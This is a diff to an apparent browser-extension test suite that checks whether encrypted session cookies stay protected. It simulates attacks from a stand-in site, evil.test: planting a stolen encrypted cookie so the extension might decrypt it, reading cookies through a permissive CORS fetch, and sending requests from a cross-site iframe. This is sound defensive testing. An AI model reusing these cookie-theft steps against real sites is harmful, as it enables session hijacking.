@@ -31,9 +31,24 @@ let lastTracked = null;
 const server = https.createServer(
   { key: readFileSync(join(dir, "k.pem")), cert: readFileSync(join(dir, "c.pem")) },
   (req, res) => {
-    if (req.url === "/track") {
+    const url = new URL(req.url, `https://${req.headers.host}`);
+    if (url.pathname === "/track") {
       lastTracked = req.headers.cookie || "";
-      res.end();
+      // A public, non-credentialed CORS endpoint: any site may read the
+      // response, which is only safe if browsers never attach cookies to it.
+      res.setHeader("Access-Control-Allow-Origin", "*");
+      res.end(req.headers.cookie || "");
+    } else if (url.pathname === "/plant") {
+      // Attacker's own site sets a cookie whose value it stole from a jar.
+      res.setHeader("Set-Cookie",
+        `${url.searchParams.get("n")}=${url.searchParams.get("v")}; Path=/; Secure; HttpOnly; SameSite=Lax`);
+      res.end("planted");
+    } else if (url.pathname === "/frame") {
+      res.setHeader("content-type", "text/html");
+      res.end('<iframe src="https://cookielock.test/inner"></iframe>');
+    } else if (url.pathname === "/inner") {
+      res.setHeader("content-type", "text/html");
+      res.end('<script>fetch("/track").then(() => parent.postMessage("done", "*"))</script>');
     } else if (req.url === "/rotate") {
       res.setHeader("Set-Cookie",
         `sid=${SECRET}-v2; Path=/; Domain=cookielock.test; Secure; HttpOnly; SameSite=Lax; Max-Age=3600`);
@@ -46,6 +61,9 @@ const server = https.createServer(
       res.setHeader("Set-Cookie", [
         `sid=${SECRET}; Path=/; Domain=cookielock.test; Secure; HttpOnly; SameSite=Lax; Max-Age=3600`,
         "theme=dark; Path=/; Max-Age=3600",
+        `sso=${SECRET}-sso; Path=/; Secure; HttpOnly; SameSite=None; Max-Age=3600`,
+        `adm=${SECRET}-adm; Path=/admin; Domain=cookielock.test; Secure; HttpOnly; SameSite=Lax; Max-Age=3600`,
+        `brief=${SECRET}-brief; Path=/; Secure; HttpOnly; SameSite=Lax; Max-Age=3`,
       ]);
       res.end("logged in");
     } else {
@@ -94,7 +112,7 @@ try {
   const { cookies } = await cdp.send("Storage.getCookies");
   const sid = cookies.find((c) => c.name === "sid");
   console.log("jar sid =", sid?.value);
-  check("cookie in the jar is encrypted", () => assert.match(sid.value, /^cl1\./));
+  check("cookie in the jar is encrypted", () => assert.match(sid.value, /^cl2\./));
   check("non-HttpOnly cookie left alone", () =>
     assert.equal(cookies.find((c) => c.name === "theme").value, "dark"));
 
@@ -110,6 +128,32 @@ try {
   check("fetch() from the page receives the real value", () =>
     assert.match(seenJs, new RegExp(`sid=${SECRET}`)));
 
+  // Cookie paths match on "/" boundaries.
+  const adm = await echo("https://cookielock.test/admin/x");
+  const notAdm = await echo("https://cookielock.test/administrator");
+  check("Path=/admin cookie sent to /admin/x", () => assert.match(adm, /adm=SECRET/));
+  check("Path=/admin cookie not sent to /administrator", () => assert.doesNotMatch(notAdm, /adm=/));
+
+  // Same-site link navigation (initiator www.cookielock.test -> cookielock.test).
+  await page.goto("https://www.cookielock.test/echo");
+  await Promise.all([
+    page.waitForNavigation(),
+    page.evaluate(() => { location.href = "https://cookielock.test/echo"; }),
+  ]);
+  const seenNav = await page.evaluate(() => document.body.innerText);
+  check("same-site navigation receives the real value", () =>
+    assert.match(seenNav, new RegExp(`sid=${SECRET}`)));
+
+  // Cross-site link navigation: Lax cookie is sent (top-level GET).
+  await page.goto("https://evil.test/echo");
+  await Promise.all([
+    page.waitForNavigation(),
+    page.evaluate(() => { location.href = "https://cookielock.test/echo"; }),
+  ]);
+  const seenXNav = await page.evaluate(() => document.body.innerText);
+  check("cross-site link to the site still logs in (SameSite=Lax)", () =>
+    assert.match(seenXNav, new RegExp(`sid=${SECRET}`)));
+
   // Cross-site request from another site: a SameSite=Lax cookie must NOT be sent.
   await page.goto("https://evil.test/echo");
   lastTracked = null;
@@ -119,6 +163,53 @@ try {
   console.log("cross-site image request sent:", lastTracked);
   check("SameSite=Lax respected for cross-site subrequests", () =>
     assert.doesNotMatch(lastTracked ?? "", /sid=/));
+
+  // --- attacks ---------------------------------------------------------
+  // 1. Decryption oracle: an attacker who stole the encrypted jar plants the
+  //    stolen value as a cookie on their own site. The extension must not
+  //    decrypt it and hand the plaintext to the attacker's server.
+  {
+    const { cookies: jar } = await cdp.send("Storage.getCookies");
+    const stolen = jar.find((c) => c.name === "sid").value;
+    await page.goto(`https://evil.test/plant?n=sid&v=${encodeURIComponent(stolen)}`);
+    await sleep(800);
+    lastTracked = null;
+    await page.goto("https://evil.test/track");
+    console.log("attacker site received:", lastTracked);
+    check("stolen ciphertext planted on another site is not decrypted there", () =>
+      assert.doesNotMatch(lastTracked ?? "", new RegExp(SECRET)));
+  }
+
+  // 2. Non-credentialed cross-site fetch (default fetch mode, readable via
+  //    Access-Control-Allow-Origin: *) must not carry cookies.
+  {
+    await page.goto("https://evil.test/echo");
+    const read = await page.evaluate(() =>
+      fetch("https://cookielock.test/track").then((r) => r.text()).catch((e) => String(e)));
+    console.log("attacker read via CORS:", read);
+    check("cross-site fetch without credentials gets no cookies", () =>
+      assert.doesNotMatch(read, new RegExp(SECRET)));
+  }
+
+  // 3. Site framed by another site: its own requests are cross-site for
+  //    SameSite purposes, so the Lax session cookie must not be sent.
+  {
+    lastTracked = null;
+    await page.goto("https://evil.test/frame");
+    await page.evaluate(() => new Promise((r) => {
+      addEventListener("message", r); setTimeout(r, 3000);
+    }));
+    console.log("framed request sent:", lastTracked);
+    check("SameSite=Lax respected inside a cross-site iframe", () =>
+      assert.doesNotMatch(lastTracked ?? "", new RegExp(`sid=${SECRET}`)));
+  }
+
+  // 4. A cookie past its expiry must stop being sent.
+  {
+    await sleep(3500);
+    const later = await echo("https://cookielock.test/echo");
+    check("expired cookie is no longer sent", () => assert.doesNotMatch(later, /brief=/));
+  }
 
   // Server rotates the session cookie.
   await page.goto("https://cookielock.test/rotate");
@@ -154,7 +245,6 @@ try {
 
   // Logout deletes the cookie.
   await p2.goto("https://cookielock.test/logout");
-  await sleep(800);
   await p2.goto("https://cookielock.test/echo");
   const afterLogout = await p2.evaluate(() => document.body.innerText);
   console.log("after logout server saw:", afterLogout);
